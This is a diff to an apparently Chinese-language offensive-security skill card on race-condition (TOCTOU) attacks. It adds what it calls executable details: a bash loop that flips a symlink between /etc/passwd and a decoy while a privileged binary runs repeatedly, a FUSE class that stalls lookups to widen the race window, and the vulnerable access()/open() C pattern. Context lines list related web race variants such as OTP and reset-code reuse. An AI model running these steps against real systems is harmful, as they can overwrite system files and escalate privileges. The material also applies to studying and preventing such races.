@@ -326,6 +326,47 @@ LOCK TABLE accounts IN EXCLUSIVE MODE;                     -- 表级锁
 
 **同源变体（都可复用本卡的三向账面对照）**：MFA 校验与受保护资源之间的竞态（一次 OTP 换多个会话）、密码重置码复用（同一码并发换两次 token）、上传-下载竞态（先传一半让服务端处理）、竞价狙击（绕过最小加价幅度）、签到/抽奖次数绕过。
 
+### 补充：offensive-toctou 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-toctou/SKILL.md`（12855 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Filesystem TOCTOU**
+
+```bash
+# Setup target — privileged binary that writes to user-supplied path after access() check
+victim --output /tmp/.attacker/output
+
+# Race loop
+while true; do
+  ln -sf /etc/passwd /tmp/.attacker/output 2>/dev/null
+  ln -sf /tmp/.attacker/legit /tmp/.attacker/output 2>/dev/null
+done &
+
+# Run victim repeatedly
+while true; do victim --output /tmp/.attacker/output; done
+```
+
+**Window-Widening Primitives**
+
+```python
+# fusepy
+class SlowFS(Operations):
+    def getattr(self, path, fh=None):
+        if path == '/trigger':
+            time.sleep(5)   # stretch the check
+        return os.lstat(self.root + path).__dict__
+```
+
+**The Core Pattern**
+
+```c
+// Vulnerable
+if (access(path, W_OK) == 0) {     // check  — resolves "path" now
+    fd = open(path, O_WRONLY);     // use    — re-resolves "path" later
+    write(fd, attacker_data, n);
+}
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
